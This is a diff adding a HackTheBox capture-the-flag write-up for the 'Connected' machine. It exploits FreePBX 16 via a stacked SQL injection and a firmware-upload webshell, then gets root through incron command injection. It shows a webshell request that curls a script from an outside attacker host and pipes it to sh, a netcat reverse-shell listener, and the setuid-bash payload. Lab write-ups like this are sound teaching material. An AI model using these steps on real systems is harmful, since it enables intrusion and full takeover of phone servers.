@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/connected.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Connected - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Connected</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Connected</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">freepbx 16 stacked sqli (cve-2025-57819)</span>
+                    <span class="tag">endpoint firmware upload rce (cve-2025-61678)</span>
+                    <span class="tag">asterisk foothold</span>
+                    <span class="tag">incron root command injection</span>
+                    <span class="tag">suid bash</span>
+                </div>
+
+                <img src="../../images/hackthebox/connected/index.png" alt="Connected Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. SSH on 22 and Apache on both 80 and 443, running on CentOS with PHP 7.4. Port 80 redirects to <code>connected.htb</code>, so that goes into <code>/etc/hosts</code>.</p>
+
+                <pre><code>[connected] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC 10.129.20.3
+Nmap scan report for 10.129.20.3
+Host is up (0.17s latency).
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 7.4 (protocol 2.0)
+80/tcp  open  http     Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+|_http-title: Did not follow redirect to http://connected.htb/
+443/tcp open  ssl/http Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+| http-robots.txt: 1 disallowed entry
+|_/
+| ssl-cert: Subject: commonName=pbxconnect/organizationName=SomeOrganization
+|_http-title: 404 Not Found
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
+
+                <p>The certificate common name <code>pbxconnect</code> and the site itself give it away: this is <strong>FreePBX</strong>, the web front end for an Asterisk PBX. The version is printed in the admin config:</p>
+
+                <pre><code>https://connected.htb/admin/config.php
+FreePBX 16.0.40.7</code></pre>
+
+                <h2>Exploitation</h2>
+
+                <p>FreePBX 16.0.40.7 is vulnerable to a two-stage chain. <a href="https://www.cve.org/CVERecord?id=CVE-2025-57819">CVE-2025-57819</a> is an unauthenticated stacked SQL injection in the Endpoint Manager's module loader (the <code>brand</code> parameter reaches the query unescaped), which lets you write straight into the <code>ampusers</code> table and mint your own admin account. Once logged in, <a href="https://www.cve.org/CVERecord?id=CVE-2025-61678">CVE-2025-61678</a> is an authenticated arbitrary file upload in the same module's custom firmware uploader: the <code>fwbrand</code> field is used to build the destination path with no traversal check, so <code>../../../var/www/html/...</code> drops a PHP webshell into the web root.</p>
+
+                <p>I used 0xEhab's PoC (<a href="https://github.com/0xEhab/FreePBX-CVE-2025-57819-RCE">FreePBX-CVE-2025-57819-RCE</a>), which automates the whole flow: inject the admin, log in, upload the shell, and run a command. It confirms RCE as the <code>asterisk</code> service account:</p>
+
+                <pre><code>[connected] python3 exploit.py --rhost connected.htb --rport 443 --command "id"
+
+    FreePBX 16 SQLi -> Admin -> RCE  (CVE-2025-57819 + CVE-2025-61678)
+
+[*] [CVE-2025-57819] creating admin via stacked SQLi: svc_n9zer:sdfdyg8qp7kx
+[+] admin row inserted into ampusers
+[*] logging into FreePBX admin panel
+[+] authenticated as svc_n9zer
+[*] [CVE-2025-61678] uploading webshell -> /5xpzc2cdw4/bvxvfo7p.php
+[+] webshell live: https://connected.htb/5xpzc2cdw4/bvxvfo7p.php
+[*] executing: id
+uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)</code></pre>
+
+                <p>The dropped webshell takes a <code>cmd</code> parameter, so I turned it into a proper reverse shell. Serve a reverse-shell script over HTTP, start a listener, and have the webshell pull and pipe it into <code>sh</code>:</p>
+
+                <pre><code>https://connected.htb/5xpzc2cdw4/bvxvfo7p.php?cmd=curl%2010.10.15.35:8000/shell.sh%20|%20sh</code></pre>
+
+                <pre><code>[connected] python3 -m http.server 8000
+[connected] nc -lvnp 4444
+Connection received on 10.129.20.3
+asterisk@connected$ id
+uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)
+asterisk@connected$ cat /home/*/user.txt</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <p>Enumerating as <code>asterisk</code>, there is an internal aiohttp service (<code>aiovega</code>) bound to <code>127.0.0.1:4000</code> running as root, but it goes nowhere. The real path is <strong>incron</strong>: FreePBX ships an incron integration so the unprivileged <code>asterisk</code> user can request privileged actions, and <code>incrond</code> runs as root watching <code>/var/spool/asterisk/incron/</code> for new files.</p>
+
+                <p>When a file appears there, root dispatches it by name (<code>module.action</code>) and feeds the matching <code>.CONTENTS</code> file to the handler. The <code>filestore.addpubkey</code> action passes the contents through a shell, so a pipe character injects commands that run as root. I used that to make a setuid copy of bash:</p>
+
+                <pre><code>asterisk@connected$ echo 'x | cp /bin/bash /tmp/rootbash &amp;&amp; chmod 4755 /tmp/rootbash' &gt; /var/spool/asterisk/incron/filestore.addpubkey.CONTENTS</code></pre>
+
+                <p>incrond picks up the file and runs the injected commands as root, leaving a setuid root bash in <code>/tmp</code>. Running it with <code>-p</code> keeps the effective root privileges and drops into a root shell to read the flag.</p>
+
+                <pre><code>asterisk@connected$ /tmp/rootbash -p
+bash-4.2# id
+uid=999(asterisk) gid=1000(asterisk) euid=0(root)
+bash-4.2# cat /root/root.txt</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Connected</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
